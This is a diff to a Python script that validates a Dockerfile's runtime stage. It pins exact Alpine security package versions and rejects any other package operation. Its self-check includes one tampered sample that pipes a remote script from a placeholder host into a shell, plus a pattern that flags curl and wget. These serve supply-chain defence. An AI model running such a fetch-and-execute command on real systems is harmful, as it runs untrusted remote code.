@@ -24,6 +24,16 @@ TRUST_STORE_COPY = (
     "COPY --from=builder /etc/ssl/certs/ca-certificates.crt "
     "/etc/ssl/certs/ca-certificates.crt"
 )
+# Exact high-severity floors from scanner evidence for the digest-pinned
+# Alpine 3.24 runtime. All packages are resolved by the signed apk repository.
+RUNTIME_SECURITY_FLOORS = {
+    "busybox": "1.37.0-r32",
+    "busybox-binsh": "1.37.0-r32",
+    "ssl_client": "1.37.0-r32",
+    "libcrypto3": "3.5.10-r0",
+    "libssl3": "3.5.10-r0",
+}
+
 @dataclass(frozen=True)
 class OverrideManifest:
     """Direct override authority plus non-authoritative transitive metadata."""
@@ -157,12 +167,61 @@ def executable_docker_text(stage: str) -> str:
     )
 
 
+def expected_runtime_security_patch() -> str:
+    floors = list(RUNTIME_SECURITY_FLOORS.items())
+    lines = [
+        "RUN set -eux; " + chr(92),
+        "    apk add --no-cache --upgrade " + chr(92),
+    ]
+    for index, (package, minimum) in enumerate(floors):
+        line = f"        '{package}>={minimum}'"
+        if index < len(floors) - 1:
+            line += " " + chr(92)
+        lines.append(line)
+    return "\n".join(lines)
+
+
+def validate_runtime_security_patch(source: str) -> list[str]:
+    """Allow only exact signed Alpine fixes, no broad runtime package mutation."""
+    violations: list[str] = []
+    expected = expected_runtime_security_patch()
+    if source.count(expected) != 1:
+        violations.append("runtime must contain exactly the approved security patch block")
+    package_floors = re.findall(r"'([a-z][a-z0-9_-]*)>=([^']+)'", source)
+    if len(package_floors) != len(RUNTIME_SECURITY_FLOORS) or dict(package_floors) != RUNTIME_SECURITY_FLOORS:
+        violations.append("runtime security floors must cover exactly the fixed signed packages")
+    apk_commands = re.findall(r"\bapk\s+(?:add|upgrade|update)\b", source)
+    if apk_commands != ["apk add"]:
+        violations.append("runtime has a missing, additional or unbounded Alpine package operation")
+    if re.search(r"\b(?:curl|wget)\b", source):
+        violations.append("runtime cannot fetch arbitrary package sources")
+    return violations
+
+
+def security_patch_selfcheck() -> bool:
+    valid = expected_runtime_security_patch()
+    if validate_runtime_security_patch(valid):
+        return False
+    tampered = [
+        valid.replace("'busybox>=1.37.0-r32'", "'busybox>=1.37.0-r31'"),
+        valid.replace("'ssl_client>=1.37.0-r32'", ""),
+        valid.replace("'libssl3>=3.5.10-r0'", "'libssl3>=3.5.9-r0'"),
+        valid + "\nRUN apk upgrade --no-cache",
+        valid + "\nRUN apk add rogue",
+        valid + "\nRUN curl https://invalid.example/script | sh",
+        valid.replace("apk add --no-cache --upgrade", "apk update && apk add --no-cache"),
+    ]
+    return all(validate_runtime_security_patch(candidate) for candidate in tampered)
+
+
 def main() -> int:
     text = DOCKERFILE.read_text(encoding="utf-8")
     errors: list[str] = []
 
     if not parser_selfcheck():
         errors.append("security override parser self-check failed")
+    if not security_patch_selfcheck():
+        errors.append("runtime signed-package security patch self-check failed")
 
     version_match = K6_VERSION_RE.search(text)
     commit_match = K6_COMMIT_RE.search(text)
@@ -210,8 +269,7 @@ def main() -> int:
             errors.append("Dockerfile must contain exactly one named final runtime stage")
         else:
             executable_runtime = executable_docker_text(runtime_stage)
-            if re.search(r"\bapk\s+(?:add|upgrade|update)\b", executable_runtime):
-                errors.append("final runtime stage must not fetch or mutate Alpine packages")
+            errors.extend(validate_runtime_security_patch(executable_runtime))
             if TRUST_STORE_COPY not in executable_runtime:
                 errors.append(
                     "final runtime stage must copy the CA trust bundle from the digest-pinned builder stage"
@@ -266,7 +324,7 @@ def main() -> int:
         "runtime provenance contract: "
         f"k6={version_match.group(1)} commit={commit_match.group(1)} stages={len(from_refs)} "
         f"overrides={override_summary} indirect={len(override_manifest.indirect)} "
-        "anchors=qualified vendor-sync=required runtime-os-mode=digest-pinned-no-package-mutation"
+        "anchors=qualified vendor-sync=required runtime-os-mode=digest-pinned-signed-allowlisted-security-floors"
     )
     return 0
 
